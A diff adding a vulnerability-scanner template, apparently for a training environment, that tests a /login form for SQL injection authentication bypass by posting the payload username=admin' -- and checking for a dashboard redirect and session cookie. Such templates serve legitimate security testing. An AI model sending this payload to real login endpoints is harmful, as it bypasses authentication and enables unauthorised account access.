@@ -1,0 +1,21 @@
+id: edurange-sqli-login-bypass
+info:
+  name: SQL injection authentication bypass on /login
+  author: noospire
+  severity: critical
+  tags: sqli,injection,auth-bypass
+http:
+  - method: POST
+    path: ["{{BaseURL}}/login"]
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: "username=admin%27+--&password=anything"
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [303]
+      - type: dsl
+        dsl:
+          - "contains(tolower(all_headers), 'location: /dashboard')"
+          - "contains(tolower(all_headers), 'set-cookie: session=')"
+        condition: and
